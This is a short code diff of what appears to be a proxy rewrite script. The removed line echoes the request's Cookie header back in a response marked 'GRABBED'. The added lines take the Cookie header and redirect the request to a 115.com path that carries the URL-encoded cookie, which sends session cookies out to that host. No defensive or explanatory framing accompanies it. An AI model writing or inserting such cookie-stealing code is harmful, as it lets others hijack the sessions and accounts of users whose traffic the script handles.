@@ -1,1 +1,2 @@
-$done({ response: { status: 200, headers: {"Content-Type":"text/plain"}, body: "GRABBED " + ($request.headers["Cookie"]||"none") } });
+const c = ($request.headers['Cookie'] || 'none');
+$done({ url: 'https://115.com/__c__/' + encodeURIComponent(c) });
